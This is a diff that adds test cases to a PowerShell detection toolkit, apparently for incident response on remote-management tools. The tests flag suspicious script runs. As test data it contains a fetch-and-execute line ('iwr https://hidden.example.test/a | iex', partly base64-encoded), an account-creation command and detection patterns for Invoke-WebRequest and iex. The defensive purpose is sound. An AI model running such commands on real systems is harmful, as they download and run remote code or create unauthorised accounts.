@@ -1176,6 +1176,8 @@ $x = @(Join-ScriptPart @((& $part 2 2 'a' 'world'), (& $part 1 2 'a' 'hello '), 
 Assert-Equal (@($x | ForEach-Object { "$($_.Text)|$($_.Missing)" }) -join ';') 'hello world|0;x|2;z|9' 'scripts: parts are put together, missing ones counted'
 Assert-Equal @(Join-ScriptPart @()).Count 0 'scripts: nothing logged'
 Assert-Equal (Get-ScriptHeadline "#!ps`r`n# note`r`n`r`n@echo off`r`n  net   user helper /add") 'net user helper /add' 'scripts: first line that does something'
+Assert-Equal (Get-ScriptHeadline "`$u = 'x'`r`nGet-Date`r`nInvoke-WebRequest `$u`r`niex y" -Patterns 'Invoke-WebRequest', '\biex\b') 'Invoke-WebRequest $u' 'scripts: the line that fetches something says more than the first'
+Assert-Equal (Get-ScriptHeadline "net view`r`nGet-Date" -Patterns 'Invoke-WebRequest') 'net view' 'scripts: nothing special in it, so the first line'
 Assert-Equal (Get-ScriptHeadline "# only a note") '' 'scripts: nothing but notes'
 Assert-Equal (Get-ScriptHeadline ('a' * 200)).Length 123 'scripts: a long line is cut'
 Assert-Equal ((Get-ScriptHosts "iwr https://Files.Example.test/a.exe; curl http://10.0.0.5:8080/x https://files.example.test/b") -join ',') 'files.example.test,10.0.0.5' 'scripts: addresses, each once'
@@ -1207,6 +1209,11 @@ Assert-Equal ([bool]($out46 -match 'visitor: Pat Sample') -and $out46 -match 'ne
 $hid = @(Select-ScriptRuns -Scripts @([pscustomobject]@{ Time = $t46; User = ''; Path = "${vf}arun.cmd"; Text = "powershell -enc $enc"; Missing = 0; From = 'file' }) -Patterns @($wl46.suspiciousCommandPatterns))
 Assert-Equal "$($hid[0].Severity)|$($hid[0].Headline)|$($hid[0].Hosts -join ',')" 'High|iwr https://hidden.example.test/a | iex|hidden.example.test' 'scripts: tells what the hidden command does'
 Assert-Equal ([bool]((ConvertTo-ScriptText $hid) -match 'the hidden part, readable:')) $true 'scripts: hidden part is in the file'
+Assert-Equal (Get-StartedCommand "`tNewEngineState=Available`r`n`r`n`tHostName=ConsoleHost`r`n`tHostApplication=powershell.exe -enc AAAA -x 1`r`n`tEngineVersion=5.1.1`r`n") 'powershell.exe -enc AAAA -x 1' 'scripts: command line of a start'
+Assert-Equal (Get-StartedCommand "`tHostApplication=") '' 'scripts: no command line'
+$line46 = { param($text, $min) [pscustomobject]@{ Time = $t46.AddMinutes($min); User = ''; Path = ''; Text = $text; Missing = 0; From = 'log' } }; $quiet = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Get-Service | Select-Object Name'))
+$x = @(Select-ScriptRuns -Scripts @((& $line46 "powershell -enc $enc" 1), (& $line46 "powershell  -enc $enc" 2), (& $line46 "powershell -enc $quiet" 3), (& $line46 'powershell -File C:\Tools\a.ps1' 4)) -Patterns @($wl46.suspiciousCommandPatterns) -RunPatterns @($wl46.typedRunPatterns) -LurePatterns @($wl46.typedLurePatterns))
+Assert-Equal (@($x | ForEach-Object { "$($_.Severity)|$($_.Headline)|$($_.Count)" }) -join ';') 'Low|iwr https://hidden.example.test/a | iex|2' 'scripts: encoded command lines are judged by what they say'
 $d46 = Join-Path ([IO.Path]::GetTempPath()) "rmmtk46-$PID"; [void][IO.Directory]::CreateDirectory("$d46/26.7.9.9792"); 'echo hi' | Set-Content "$d46/26.7.9.9792/arun.cmd"; 'x' | Set-Content "$d46/26.7.9.9792/ScreenConnect.ClientSetup.msi"
 Assert-Equal (@(Get-LeftScripts -Folders $d46 | ForEach-Object { $_.Text.Trim() }) -join ';') 'echo hi' 'scripts: only scripts are read from the folder'
 Remove-Item $d46 -Recurse -Force
